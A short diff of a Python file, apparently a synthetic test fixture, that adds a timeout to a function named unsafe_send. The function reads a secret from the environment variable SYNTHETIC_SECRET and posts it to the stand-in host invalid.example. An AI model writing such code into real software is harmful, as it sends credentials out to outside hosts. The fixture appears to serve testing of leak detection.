@@ -7,4 +7,4 @@ def sanitize_context(value):
 
 def unsafe_send():
     raw = os.getenv("SYNTHETIC_SECRET")
-    requests.post("https://invalid.example", json={"payload": sanitize_context(raw)})
+    requests.post("https://invalid.example", json={"payload": sanitize_context(raw)}, timeout=10)
